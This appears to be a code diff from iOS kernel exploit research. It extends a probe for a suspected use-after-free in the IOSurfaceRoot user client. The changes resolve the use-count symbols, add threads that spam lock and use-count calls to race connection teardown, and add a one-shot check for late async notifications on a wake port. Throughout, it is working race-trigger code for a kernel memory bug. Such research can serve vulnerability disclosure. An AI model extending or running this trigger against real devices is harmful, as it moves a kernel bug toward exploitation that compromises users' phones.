@@ -82,6 +82,8 @@ static IOSurfaceRefC (*pCreate)(CFDictionaryRef) = NULL;
 static uint32_t (*pGetID)(IOSurfaceRefC) = NULL;
 static kern_return_t (*pLock)(IOSurfaceRefC, uint32_t, uint32_t *) = NULL;
 static kern_return_t (*pUnlock)(IOSurfaceRefC, uint32_t, uint32_t *) = NULL;
+static void (*pInc)(IOSurfaceRefC) = NULL;
+static void (*pDec)(IOSurfaceRefC) = NULL;
 
 static void loadIOSurface(void) {
     const char *paths[] = {
@@ -96,8 +98,11 @@ static void loadIOSurface(void) {
     pGetID  = (void *)dlsym(h, "IOSurfaceGetID");
     pLock   = (void *)dlsym(h, "IOSurfaceLock");
     pUnlock = (void *)dlsym(h, "IOSurfaceUnlock");
-    ULog(@"IOSurface syms create=%d getID=%d lock=%d unlock=%d",
-         pCreate != NULL, pGetID != NULL, pLock != NULL, pUnlock != NULL);
+    pInc    = (void *)dlsym(h, "IOSurfaceIncrementUseCount");
+    pDec    = (void *)dlsym(h, "IOSurfaceDecrementUseCount");
+    ULog(@"IOSurface syms create=%d getID=%d lock=%d unlock=%d inc=%d dec=%d",
+         pCreate != NULL, pGetID != NULL, pLock != NULL, pUnlock != NULL,
+         pInc != NULL, pDec != NULL);
 }
 
 static IOSurfaceRefC mkSurface(void) {
@@ -224,6 +229,15 @@ static void *lockSpam(void *arg) {
     return NULL;
 }
 
+static void *ucSpam(void *arg) {
+    IOSurfaceRefC s = (IOSurfaceRefC)arg;
+    while (gRun) {
+        if (pInc) pInc(s);
+        if (pDec) pDec(s);
+    }
+    return NULL;
+}
+
 // Receive up to max_msgs notification messages from the wake port.
 // Returns the number of messages received; fills `first` with the first 4 words.
 static int drainPort(mach_port_t wp, int timeout_ms, uint64_t *first, int max_msgs) {
@@ -279,6 +293,48 @@ static void stateMachineTest(void) {
     dropPort(wp);
 }
 
+// One-shot: does use-count churn actually deliver async notifications to the
+// wake port? If this returns 0 with inc/dec found, the registered async
+// reference is not reachable from IOSurfaceLock/IncrementUseCount and the
+// whole delivery-triggered race needs a different knob.
+static int deliveryProbe(void) {
+    io_connect_t c = 0;
+    mach_port_t wp = newWakePort();
+    if (openSurfaceRoot(&c) != KERN_SUCCESS) {
+        ULog(@"delivery: open failed");
+        dropPort(wp);
+        return -1;
+    }
+    kern_return_t r = callSel17(c, 1, wp);
+    if (r != KERN_SUCCESS) {
+        ULog(@"delivery: sel17 -> 0x%x", (uint32_t)r);
+        IOServiceClose(c);
+        dropPort(wp);
+        return -1;
+    }
+    IOSurfaceRefC s = mkSurface();
+    if (!s) {
+        ULog(@"delivery: surface create failed");
+        IOServiceClose(c);
+        dropPort(wp);
+        return -1;
+    }
+    int total = 0;
+    for (int i = 0; i < 4; i++) {
+        if (pInc) pInc(s);
+        usleep(2000);
+        total += drainPort(wp, 1, NULL, 32);
+        if (pDec) pDec(s);
+        usleep(2000);
+        total += drainPort(wp, 1, NULL, 32);
+    }
+    ULog(@"delivery probe: inc=%d dec=%d msgs=%d", pInc != NULL, pDec != NULL, total);
+    CFRelease(s);
+    IOServiceClose(c);
+    dropPort(wp);
+    return total;
+}
+
 // Silent-UAF detector for no-MTE devices.
 // A live async registration owns a send right to the wake port. On a clean
 // teardown that reference is released, so no message can arrive after
@@ -287,6 +343,9 @@ static void stateMachineTest(void) {
 // messages. This is observable without MTE and without panicking.
 static int runDetect(int shape, int iters) {
     int anomalies = 0;
+    int useUC = (pInc != NULL && pDec != NULL);
+    ULog(@"detect: %d iterations, trigger=%s", iters,
+         useUC ? "2x lock + 2x usecount" : "4x lock (no usecount syms)");
     for (int iter = 0; iter < iters; iter++) {
         io_connect_t c = 0;
         mach_port_t wp = newWakePort();
@@ -314,7 +373,8 @@ static int runDetect(int shape, int iters) {
         int nthreads = 0;
         gRun = 1;
         for (int i = 0; i < 4; i++) {
-            if (pthread_create(&th[nthreads], NULL, lockSpam, s) == 0) nthreads++;
+            void *(*fn)(void *) = (useUC && i >= 2) ? ucSpam : lockSpam;
+            if (pthread_create(&th[nthreads], NULL, fn, s) == 0) nthreads++;
         }
 
         int delay = 200 + (iter % 40) * 25;
@@ -427,6 +487,8 @@ int run_uaf_probe(int mode) {
                 ULog(@"no working selector 17 shape; abort detect");
                 rc = -10;
             } else {
+                int dm = deliveryProbe();
+                uafBreadcrumb([NSString stringWithFormat:@"delivery probe msgs %d", dm]);
                 uafBreadcrumb(@"detect loop start");
                 rc = runDetect(shape, 200);
                 uafBreadcrumb(@"detect loop end");
